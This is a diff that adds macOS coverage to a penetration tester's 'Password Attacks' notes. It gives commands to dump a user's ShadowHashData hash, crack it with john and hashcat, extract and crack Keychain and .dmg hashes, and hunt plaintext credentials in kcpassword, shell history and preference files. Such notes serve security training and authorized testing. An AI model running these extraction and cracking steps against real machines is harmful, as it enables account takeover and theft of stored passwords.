@@ -1,12 +1,10 @@
 # Password Attacks
 
-#passwordcracking #passwords #auth #authentication #hashcat #PassTheHash #PassTheTicket #Kerberos #Kerberoasting #ASREPRoasting #Timeroasting #DCSync #DPAPI #NTDS #LSASS #PPL #GPP #CredentialHunting
+#passwordcracking #passwords #auth #authentication #hashcat #PassTheHash #PassTheTicket #Kerberos #Kerberoasting #ASREPRoasting #Timeroasting #DCSync #DPAPI #NTDS #LSASS #PPL #GPP #CredentialHunting #macos #Keychain #FileVault
 
 ## What is this?
 
-Extract, capture, and crack credentials from Windows and Linux systems. Windows: SAM/LSASS/NTDS.dit hash extraction, Pass-the-Hash (PTH), Pass-the-Ticket (PTT). Linux: harvesting from configs, history, and memory. Network captures for cleartext creds. Offline cracking with hashcat and john. Pairs with [[Login Brute Forcing]], [[Windows Priv Esc]], [[Pivoting, Tunneling & Port Forwarding]].
-
-> [!note] **macOS** credential attacks aren't covered in this note yet. Start from: login Keychain loot → [[Tools/Credential Dumping/chainbreaker|chainbreaker]] (crack the Keychain password with hashcat `-m 23100`); Kerberos from a domain-joined Mac → [[Tools/AD/Bifrost|Bifrost]]; [[Tools/Credential Dumping/LaZagne|LaZagne]] also has a macOS build.
+Extract, capture, and crack credentials from Windows, Linux, and macOS systems. Windows: SAM/LSASS/NTDS.dit hash extraction, Pass-the-Hash (PTH), Pass-the-Ticket (PTT). Linux: harvesting from configs, history, and memory. macOS: ShadowHashData, Keychain, FileVault. Network captures for cleartext creds. Offline cracking with hashcat and john. Pairs with [[Login Brute Forcing]], [[Windows Priv Esc]], [[Pivoting, Tunneling & Port Forwarding]].
 
 > [!note] Protocol reference — how NTLM challenge-response works, and *why* hash-dumping / PtH / Net-NTLMv2 capture / relay are possible: [[Standards & Protocols/NTLM|NTLM]].
 
@@ -33,6 +31,8 @@ Extract, capture, and crack credentials from Windows and Linux systems. Windows:
 | [[Tools/Auth/keytabextract\|keytabextract.py]] | Extract hashes from Kerberos keytab |
 | [[Tools/Auth/Firefox Decrypt\|firefox_decrypt.py]] | Decrypt Firefox saved passwords |
 | [[Tools/Network/PCredz\|PCredz]] | Extract creds from network captures |
+| [[Tools/Credential Dumping/chainbreaker\|chainbreaker]] | macOS Keychain parse / hash extraction |
+| [[Tools/AD/Bifrost\|Bifrost]] | Kerberos from a domain-joined macOS host |
 
 ---
 
@@ -75,6 +75,9 @@ hashcat --force password.list -r /usr/share/hashcat/rules/best64.rule --stdout |
 | `18200` | ASREPRoast (AS-REP, RC4 / etype 23) |
 | `32100` / `32200` | ASREPRoast (AS-REP, AES128 / AES256) |
 | `31300` | Timeroast (MS-SNTP) |
+| `7100` | macOS 10.8+ login (`$ml$`; `122`/`1722` for 10.4–10.7) |
+| `23100` | Apple Keychain |
+| `16700` / `18300` | FileVault 2 (CoreStorage) / FileVault on APFS |
 | `13400` / `34300` | KeePass KDBX v2-v3 / KDBX v4 |
 | `22100` | BitLocker |
 | `3200` | bcrypt |
@@ -644,6 +647,102 @@ john --show /tmp/unshadowed.hashes
 
 > [!note] Check the prefix before choosing a cracker. hashcat takes the `unshadow` output directly for `$6$` lines, but drops `$y$` lines with a token-length error. yescrypt is also deliberately slow, so on CPU john it only makes sense with a small, targeted wordlist.
 
+## macOS — Credential Harvesting
+
+macOS keeps its secrets in three stores, each the analog of something above:
+
+| Store | Holds | Windows / Linux analog |
+|---|---|---|
+| `/var/db/dslocal/nodes/Default/users/<user>.plist` | local account login hash (**ShadowHashData**) | SAM / `/etc/shadow` |
+| `~/Library/Keychains/login.keychain-db` | saved passwords, keys, certs, secure notes | Credential Manager + DPAPI / GNOME Keyring |
+| FileVault / APFS volume metadata | the disk-encryption key | BitLocker / LUKS |
+
+All three need **root** on a live box, or the file lifted off a stolen disk, Time Machine backup, or `.dmg`.
+
+### Local Account Hash (ShadowHashData)
+
+The per-user plist is a *binary* plist with the PBKDF2 parameters nested as a hex-encoded plist inside the `ShadowHashData` key. Either unwrap it on the box, or take the whole plist and let `mac2john` do the unwrapping:
+
+```bash
+# On the target (root) — the unwrap chain documented in mac2john's own source
+sudo defaults read /var/db/dslocal/nodes/Default/users/victim.plist ShadowHashData \
+  | tr -dc 0-9a-f | xxd -r -p | plutil -convert xml1 - -o -
+
+# Or just exfil the plist and parse it on your box
+sudo cp /var/db/dslocal/nodes/Default/users/victim.plist /tmp/
+```
+
+```bash
+# On Kali — mac2john (formerly ml2john) emits a john line
+mac2john victim.plist > mac.hash
+# victim:$pbkdf2-hmac-sha512$<iterations>.<salt_hex>.<hash_hex>:501:20:Victim User:/bin/zsh:victim.plist
+
+# john eats that line as-is (it calls the format "GRUB2 / OS X 10.8+")
+john --format=PBKDF2-HMAC-SHA512 --wordlist=/usr/share/wordlists/rockyou.txt mac.hash
+
+# hashcat wants the $ml$ layout instead: $ml$<iterations>$<salt>$<hash>
+sed -E 's/^[^:]*:\$pbkdf2-hmac-sha512\$([0-9]+)\.([0-9a-f]+)\.([0-9a-f]+):.*/$ml$\1$\2$\3/' mac.hash > ml.hash
+hashcat -m 7100 ml.hash /usr/share/wordlists/rockyou.txt
+```
+
+> [!note] The `sed` is a pure re-layout, not a conversion: mac2john already truncates the stored entropy to the 64 bytes `-m 7100` expects, so the same salt and hash just move from `.`-separated to `$`-separated (verified round-trip on a self-made test hash). Real Macs tune the iteration count per machine, typically into the tens of thousands, so this is a **slow** hash — bring a targeted wordlist and rules, not raw rockyou. Legacy systems: `-m 122` (10.4–10.6) and `-m 1722` (10.7), john `xsha` / `xsha512`.
+
+### Keychain
+
+The login keychain is unlocked by the account's login password, so cracking the hash above usually hands you the keychain too. Full tooling (offline parse with chainbreaker, the live `security` CLI, and the GUI-prompt tradeoff) is in [[Tools/Credential Dumping/chainbreaker|chainbreaker]]; the crackable-hash path:
+
+```bash
+# Pull a crackable hash out of a stolen keychain file
+keychain2john ~/Library/Keychains/login.keychain-db > kc.hash
+# login.keychain-db:$keychain$*<salt>*<iv>*<ciphertext>
+
+hashcat -m 23100 --username kc.hash /usr/share/wordlists/rockyou.txt   # Apple Keychain
+john --format=keychain --wordlist=/usr/share/wordlists/rockyou.txt kc.hash
+```
+
+> [!warning] `keychain2john` prefixes the **filename** to the hash, so bare `hashcat -m 23100` dies with a *Token length exception*. Pass `--username` (as above) or strip the prefix with `cut -d: -f2-`. Same trap as timeroast output.
+
+> Chrome/Edge on macOS encrypt their cookie and login stores with a key held *in the keychain* ("Chrome Safe Storage"), so the keychain is the prerequisite for browser loot here — the macOS equivalent of needing DPAPI on Windows.
+
+### Encrypted Volumes & Disk Images
+
+| Target | hashcat | john |
+|---|---|---|
+| FileVault 2 (CoreStorage) | `-m 16700` | `--format=FVDE` |
+| FileVault on **APFS** (10.13+, the modern default) | `-m 18300` | *(no APFS format)* |
+| `.dmg` disk image | *(no hashcat mode)* | `dmg2john image.dmg > dmg.hash` → `--format=dmg` |
+
+```bash
+# A password-protected .dmg is john-only — there is no hashcat DMG mode
+dmg2john backup.dmg > dmg.hash
+john --format=dmg --wordlist=/usr/share/wordlists/rockyou.txt dmg.hash
+```
+
+### Credential Hunting
+
+```bash
+# Autologin password — present only when automatic login is enabled.
+# NOT encrypted: the login password XOR'd with a fixed, published key → instantly reversible.
+sudo ls -l /etc/kcpassword
+
+# Shell history (zsh is the default shell since Catalina)
+cat ~/.zsh_history ~/.bash_history 2>/dev/null
+
+# Config-profile payloads and app plists often carry service creds in cleartext
+sudo grep -rinE "password|passwd|secret|token" /Library/Preferences /Library/Managed\ Preferences 2>/dev/null
+grep -rinE "password|secret|token" ~/Library/Preferences 2>/dev/null
+ls -l ~/Library/Keychains/ /Library/Keychains/        # grab these whole
+
+# Time Machine backups hold older plists and keychains — often with retired passwords still valid elsewhere
+ls /Volumes/*/Backups.backupdb/ 2>/dev/null
+```
+
+[[Tools/Credential Dumping/LaZagne|LaZagne]] ships a macOS build (`Mac/` in the repo) and sweeps most of the above in one pass.
+
+### Domain-Joined Macs
+
+Macs bound to AD do normal Kerberos, so everything in the Pass-the-Ticket sections applies — with Apple's Heimdal rather than MIT krb5, and `ccache`s typically in the **keychain or an API cache** instead of `/tmp`. Drive it natively with [[Tools/AD/Bifrost|Bifrost]] (TGT/TGS requests, kerberoasting, S4U, ticket dump) rather than shipping over Rubeus or impacket.
+
 ---
 
 ## Network Credential Capture
@@ -953,6 +1052,10 @@ hashcat -m 34300 keepass.hash /usr/share/wordlists/rockyou.txt   # KDBX v4 ($kee
 | OverPass the Hash → TGT | `Rubeus.exe asktgt /domain:X /user:Y /aes256:<key> /nowrap` |
 | Extract Firefox saved creds | `python3 firefox_decrypt.py` |
 | DPAPI masterkey decrypt | `impacket-dpapi masterkey -file MasterKey -sid <SID> -password 'pass'` |
+| Crack macOS login hash | `mac2john user.plist > mac.hash; john --format=PBKDF2-HMAC-SHA512 mac.hash --wordlist=rockyou.txt` |
+| Same, with hashcat | re-lay out to `$ml$<iter>$<salt>$<hash>` → `hashcat -m 7100 ml.hash rockyou.txt` |
+| Crack macOS Keychain | `keychain2john login.keychain-db > kc.hash; hashcat -m 23100 --username kc.hash rockyou.txt` |
+| Crack a `.dmg` (john only) | `dmg2john backup.dmg > d.hash; john --format=dmg d.hash --wordlist=rockyou.txt` |
 | Crack password-protected file | `office2john file.docx > f.hash; john f.hash --wordlist=rockyou.txt` |
 | Crack KeePass DB | `keepass2john database.kdbx > kp.hash; hashcat -m 13400 kp.hash rockyou.txt` (KDBX4 → `-m 34300`) |
 | Extract creds from pcap | `python3 /opt/PCredz/Pcredz -f capture.pcap` |
